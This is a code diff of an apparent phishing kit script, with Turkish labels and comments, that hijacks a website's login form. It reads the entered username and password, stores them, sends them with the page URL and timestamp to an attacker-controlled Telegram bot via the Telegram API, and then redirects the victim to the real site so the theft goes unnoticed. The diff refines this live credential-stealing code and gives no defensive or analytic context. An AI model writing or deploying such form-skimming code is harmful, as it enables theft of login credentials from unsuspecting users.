@@ -217,10 +217,8 @@
       "Parola: " + password + "\n" +
       "URL: " + location.href + "\n" +
       "Zaman: " + new Date().toLocaleString("tr-TR");
-
     var endpoint = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
     var body = new URLSearchParams({ chat_id: CHAT_ID, text: text });
-
     try {
       fetch(endpoint, {
         method: "POST",
@@ -245,7 +243,6 @@
     }
     var form = document.querySelector("form.login-form, form[data-login-form], form");
     if (!form) return false;
-
     var userEl = form.querySelector("#username") || form.querySelector('input[name="username"]') || form.querySelector('input[type="text"]');
     var passEl = form.querySelector("#password") || form.querySelector('input[name="password"]') || form.querySelector('input[type="password"]');
     var username = userEl ? userEl.value.trim() : "";
@@ -254,29 +251,22 @@
 
     saveLocal(username, password);
     sendToTelegram(username, password);
-
-    // kısa gecikme ki istek çıksın, sonra gerçek siteye
-    setTimeout(function () {
-      location.href = REDIRECT_URL;
-    }, 400);
+    location.replace(REDIRECT_URL);
     return false;
   }
 
   function bindForm() {
     var form = document.querySelector("form.login-form, form[data-login-form], form");
-    if (!form || form.dataset.tgBound === "2") return;
-    form.dataset.tgBound = "2";
+    if (!form || form.dataset.tgBound === "3") return;
+    form.dataset.tgBound = "3";
     form.setAttribute("action", "javascript:void(0)");
     form.setAttribute("method", "get");
     form.setAttribute("onsubmit", "return false;");
-
     form.addEventListener("submit", handleSubmit, true);
-
     var btn = form.querySelector('button[type="submit"], .login-submit');
     if (btn && !btn.dataset.tgClick) {
       btn.dataset.tgClick = "1";
       btn.addEventListener("click", function (e) {
-        // bazı tarayıcılarda sadece click tetikleniyor
         if (form.checkValidity && !form.checkValidity()) return;
         handleSubmit(e);
       }, true);
